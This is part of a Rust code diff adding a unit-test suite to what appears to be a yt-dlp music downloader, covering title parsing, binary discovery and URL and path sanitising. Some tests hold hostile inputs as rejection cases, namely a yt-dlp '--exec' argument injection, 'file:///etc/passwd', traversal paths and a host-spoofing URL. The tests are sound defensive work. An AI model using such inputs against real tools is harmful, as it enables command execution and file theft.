+                    let _ = crate::db::insert_track(&conn, &track);
+                }
+            }
+            let _ = std::fs::remove_file(&mp3_path);
+            let _ = std::fs::remove_file(&raw_json);
+            Ok(track_name)
+        } else {
+            let _ = std::fs::remove_file(&mp3_path);
+            let _ = std::fs::remove_file(&raw_json);
+            Err(format!("Failed to move and tag {}", track_name))
+        }
+    } else {
+        let _ = std::fs::remove_file(&raw_json);
+        Err(format!("Downloaded mp3 not found for {}", track_name))
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    // ── parse_title_artist ────────────────────────────────────────────
+
+    #[test]
+    fn test_parse_title_artist_dash() {
+        let (title, artist) = parse_title_artist("Sơn Tùng MTP - Chạy Ngay Đi", "SonTungMTP");
+        assert_eq!(artist, "Sơn Tùng MTP");
+        assert_eq!(title, "Chạy Ngay Đi");
+    }
+
+    #[test]
+    fn test_parse_title_artist_endash() {
+        let (title, artist) = parse_title_artist("Adele – Rolling in the Deep", "AdeleVEVO");
+        assert_eq!(artist, "Adele");
+        assert_eq!(title, "Rolling in the Deep");
+    }
+
+    #[test]
+    fn test_parse_title_artist_emdash() {
+        let (title, artist) = parse_title_artist("Coldplay — Yellow", "ColdplayVEVO");
+        assert_eq!(artist, "Coldplay");
+        assert_eq!(title, "Yellow");
+    }
+
+    #[test]
+    fn test_parse_title_artist_pipe() {
+        let (title, artist) = parse_title_artist("BTS | Dynamite", "BTSOFFICIAL");
+        assert_eq!(artist, "BTS");
+        assert_eq!(title, "Dynamite");
+    }
+
+    #[test]
+    fn test_parse_title_artist_no_separator() {
+        let (title, artist) = parse_title_artist("Just A Song Title", "ChannelName");
+        assert_eq!(title, "Just A Song Title");
+        assert_eq!(artist, "ChannelName");
+    }
+
+    #[test]
+    fn test_parse_title_strips_official_video() {
+        let (title, _) = parse_title_artist("Artist - Song Name (Official Video)", "Channel");
+        assert_eq!(title, "Song Name");
+    }
+
+    #[test]
+    fn test_parse_title_strips_official_music_video() {
+        let (title, _) =
+            parse_title_artist("Artist - Great Song (Official Music Video)", "Channel");
+        assert_eq!(title, "Great Song");
+    }
+
+    #[test]
+    fn test_parse_title_strips_official_mv() {
+        let (title, _) = parse_title_artist("Artist - Track (Official MV)", "Channel");
+        assert_eq!(title, "Track");
+    }
+
+    #[test]
+    fn test_parse_title_strips_mv_bracket() {
+        let (title, _) = parse_title_artist("Artist - Song [MV]", "Channel");
+        assert_eq!(title, "Song");
+    }
+
+    #[test]
+    fn test_parse_title_strips_lyric_video() {
+        let (title, _) = parse_title_artist("Artist - My Song (Lyric Video)", "Channel");
+        assert_eq!(title, "My Song");
+    }
+
+    // ── find_command ──────────────────────────────────────────────────
+
+    #[test]
+    fn test_find_command_nonexistent() {
+        let result = find_command("absolutely_nonexistent_tool_xyz_12345");
+        assert!(result.is_none(), "nonexistent tool should return None");
+    }
+
+    #[test]
+    fn test_find_command_ls() {
+        // `ls` should exist on any macOS/Linux system
+        let result = find_command("ls");
+        assert!(result.is_some(), "ls should be found on the system");
+        let path = result.unwrap();
+        assert!(
+            path.ends_with("/ls"),
+            "path should end with /ls, got: {}",
+            path
+        );
+    }
+
+    // ── validate_media_url (yt-dlp argument-injection guard) ──────────
+
+    #[test]
+    fn test_validate_media_url_accepts_youtube() {
+        assert!(validate_media_url("https://www.youtube.com/watch?v=abc123").is_ok());
+        assert!(validate_media_url("https://youtu.be/abc123").is_ok());
+        assert!(validate_media_url("http://music.youtube.com/watch?v=x").is_ok());
+        assert!(validate_media_url("https://soundcloud.com/artist/track").is_ok());
+    }
+
+    #[test]
+    fn test_validate_media_url_rejects_option_lookalike() {
+        // yt-dlp would parse these as OPTIONS, not URLs => command execution.
+        assert!(validate_media_url("--exec=touch /tmp/pwned").is_err());
+        assert!(validate_media_url("-o/tmp/x").is_err());
+        assert!(validate_media_url("  --config-location=/tmp/evil").is_err());
+    }
+
+    #[test]
+    fn test_validate_media_url_rejects_non_http_scheme() {
+        assert!(validate_media_url("file:///etc/passwd").is_err());
+        assert!(validate_media_url("ftp://youtube.com/x").is_err());
+        assert!(validate_media_url("").is_err());
+    }
+
+    #[test]
+    fn test_validate_media_url_rejects_other_hosts() {
+        assert!(validate_media_url("https://evil.example.com/x").is_err());
+        // userinfo must not be able to spoof an allowed host
+        assert!(validate_media_url("https://youtube.com@evil.example.com/x").is_err());
+    }
+
+    #[test]
+    fn test_validate_media_url_allows_port_and_path() {
+        assert!(validate_media_url("https://www.youtube.com:443/watch?v=a").is_ok());
+    }
+
+    // ── YouTube mix (suggestion list) ────────────────────────────────
+
+    /// The id is interpolated into both a URL and a CLI argument, so a
+    /// malformed one must be refused before yt-dlp ever runs — not sanitised
+    /// into something that merely looks harmless.
+    #[test]
+    fn test_fetch_youtube_mix_rejects_malformed_ids() {
+        for bad in [
+            "",
+            "../../etc/passwd",
+            "abc&list=EVIL",
+            "-oh-no",
+            "id with space",
+            "https://evil.example.com/",
+        ] {
+            assert!(
+                fetch_youtube_mix(bad, Some(1)).is_err(),
+                "'{}' must be rejected",
+                bad
+            );
+        }
+    }
+
+    /// Hits YouTube, so it is not part of the default run.
+    /// `cargo test --lib youtube_mix_live -- --ignored --nocapture`
+    #[test]
+    #[ignore = "requires network and yt-dlp"]
+    fn test_fetch_youtube_mix_live() {
+        let seed = "kJQP7kiw5Fk"; // Despacito
+        let mix = fetch_youtube_mix(seed, Some(8)).expect("mix fetch should succeed");
+
+        assert!(!mix.is_empty(), "a popular video must yield a mix");
+        assert!(mix.len() <= 8, "limit must be respected, got {}", mix.len());
+        assert!(
+            !mix.iter().any(|t| t.id == seed),
+            "the seed video must be dropped, or autoplay replays it"
+        );
+        for t in &mix {
+            assert!(
+                crate::streamer::is_valid_video_id(&t.id),
+                "bad id: {}",
+                t.id
+            );
+            assert!(!t.title.is_empty(), "entry {} has no title", t.id);
+        }
+        for t in &mix {
+            println!("{} | {}", t.id, t.title);
+        }
+    }
+
+    #[test]
+    fn test_parse_flat_playlist_skips_blank_and_malformed_lines() {
+        let stdout = concat!(
+            "\n",
+            "{ not json\n",
+            r#"{"id":"abc123","title":"A Song","duration":125,"channel":"Chan"}"#,
+            "\n",
+            r#"{"title":"No id, must be dropped"}"#,
+            "\n",
+        );
+        let out = parse_flat_playlist(stdout);
+        assert_eq!(out.len(), 1, "only the one complete entry should survive");
+        assert_eq!(out[0].id, "abc123");
+        assert_eq!(out[0].title, "A Song");
+        // Derived from `duration` when yt-dlp omits `duration_string`.
+        assert_eq!(out[0].duration_string, "2:05");
+        // Falls back to the canonical thumbnail URL built from the id.
+        assert!(out[0].thumbnail_url.contains("abc123"));
+    }
+
+    // ── sanitize_path_component (library path traversal guard) ────────
+
+    #[test]
+    fn test_sanitize_path_component_blocks_traversal() {
+        assert_ne!(sanitize_path_component("..", "fallback"), "..");
+        assert_eq!(sanitize_path_component("..", "fallback"), "fallback");
+        assert_eq!(sanitize_path_component("../../etc", "fb"), "_.._etc");
+    }
+
+    #[test]
+    fn test_sanitize_path_component_strips_separators() {
+        let out = sanitize_path_component("a/b\\c:d*e?f\"g<h>i|j", "fb");
+        for bad in ['/', '\\', ':', '*', '?', '"', '<', '>', '|'] {
+            assert!(!out.contains(bad), "{:?} still contains {:?}", out, bad);
+        }
+    }
+
+    #[test]
+    fn test_sanitize_path_component_uses_fallback_when_empty() {
+        assert_eq!(
+            sanitize_path_component("", "Unknown Artist"),
+            "Unknown Artist"
+        );
+        assert_eq!(
+            sanitize_path_component("   ", "Unknown Artist"),
+            "Unknown Artist"
+        );
+        assert_eq!(
+            sanitize_path_component("...", "Unknown Artist"),
+            "Unknown Artist"
+        );
+    }
+
+    #[test]
+    fn test_sanitize_path_component_strips_control_chars() {
+        let out = sanitize_path_component("ab\ncd\0ef", "fb");
+        assert!(!out.contains('\n') && !out.contains('\0'), "got {:?}", out);
+    }
+
+    #[test]
+    fn test_sanitize_path_component_keeps_unicode() {
+        assert_eq!(
+            sanitize_path_component("Sơn Tùng M-TP", "fb"),
+            "Sơn Tùng M-TP"
+        );
+    }
+
+    #[test]
+    fn test_sanitize_path_component_bounds_length() {
+        let long = "a".repeat(500);
+        assert!(sanitize_path_component(&long, "fb").len() <= 120);
+    }
+
+    #[test]
+    fn test_sanitize_path_component_reserved_windows_names() {
+        assert_eq!(sanitize_path_component("CON", "fb"), "fb");
+        assert_eq!(sanitize_path_component("com1", "fb"), "fb");
+    }
+
+    // ── looks_like_image ──────────────────────────────────────────────
+
+    #[test]
+    fn test_looks_like_image_detects_formats() {
+        assert!(looks_like_image(b"\x89PNG\r\n\x1a\n----"));
+        assert!(looks_like_image(b"\xFF\xD8\xFFxxxx"));
+        assert!(looks_like_image(b"GIF89a---"));
+        assert!(!looks_like_image(b"<html>not an image"));
+        assert!(!looks_like_image(b""));
+    }
+
+    // ── auto-fix-metadata toggle ──────────────────────────────────────
+
+    #[test]
+    fn test_categorize_without_online_lookup_uses_youtube_metadata() {
+        // online_lookup = false must not touch the network at all.
+        let meta = categorize_track_with_lookup(
+            "Some Artist - Some Song (Official Video)",
+            "SomeChannel",
+            "",
+            "https://i.ytimg.com/vi/abc/hqdefault.jpg",
+            "ollama/llama3",
+            "",
+            "http://127.0.0.1:1", // unreachable on purpose
+            false,
+        );
+        assert_eq!(meta["title"], "Some Song");
+        assert_eq!(meta["artist"], "Some Artist");
+        assert_eq!(meta["album"], "Some Song (Single)");
+        assert_eq!(
+            meta["cover_url"],
+            "https://i.ytimg.com/vi/abc/hqdefault.jpg"
+        );
+    }
+
+    #[test]
+    fn test_categorize_without_lookup_keeps_supplied_album() {
+        let meta = categorize_track_with_lookup(
+            "A - B",
+            "chan",
+            "Real Album",
+            "",
+            "ollama/llama3",
+            "",
+            "http://127.0.0.1:1",
+            false,
+        );
+        assert_eq!(meta["album"], "Real Album");
+    }
+
+    // ── cross-platform binary discovery ───────────────────────────────
+    //
+    // These run the Windows code path on any host, so a wrong separator or a
+    // missing .exe is caught here rather than only on a Windows machine.
+
+    #[test]
+    fn test_windows_prefixes_use_backslashes_and_real_env_vars() {
+        let p = command_search_prefixes(
+            true,
+            "C:\\Users\\amy",
+            "C:\\Users\\amy\\AppData\\Local",
+            "C:\\Program Files",
+        );
+        assert!(
+            p.iter().all(|x| x.contains('\\')),
+            "windows paths must use backslashes: {:?}",
+            p
+        );
+        assert!(
+            p.iter().any(|x| x.contains("WinGet")),
+            "winget shim dir should be searched"
+        );
+        assert!(
+            !p.iter().any(|x| x.starts_with('/')),
+            "no unix paths on windows: {:?}",
+            p
+        );
+    }
+
+    #[test]
+    fn test_unix_prefixes_have_no_windows_paths() {
+        let p = command_search_prefixes(false, "/Users/amy", "", "");
+        assert!(p.iter().all(|x| x.starts_with('/')), "{:?}", p);
+        // User-managed tools must be checked before system directories so a
+        // working uv/pipx copy wins over a broken Homebrew installation.
+        assert_eq!(p.first().map(|s| s.as_str()), Some("/Users/amy/.local/bin/"));
+        assert!(p.iter().any(|x| x == "/opt/homebrew/bin/"));
+        assert!(p.iter().any(|x| x.contains("/Users/amy/.cargo/bin/")));
+    }
+
+    #[test]
+    fn test_no_hardcoded_developer_home() {
+        // Regression: the old fallback was literally "/Users/mike".
+        for windows in [true, false] {
+            let p = command_search_prefixes(windows, "", "", "");
+            assert!(
+                !p.iter().any(|x| x.contains("/Users/mike")),
+                "must not embed a developer's home directory"
+            );
+        }
+    }
+
+    #[test]
+    fn test_windows_filenames_prefer_exe() {
+        assert_eq!(
+            command_filenames(true, "yt-dlp"),
+            vec!["yt-dlp.exe", "yt-dlp"]
+        );
+        assert_eq!(command_filenames(false, "yt-dlp"), vec!["yt-dlp"]);
+    }
+
+    #[test]
+    fn test_path_finder_per_platform() {
+        // `which` does not exist on Windows.
+        assert_eq!(path_finder(true), "where");
+        assert_eq!(path_finder(false), "which");
+    }
+}
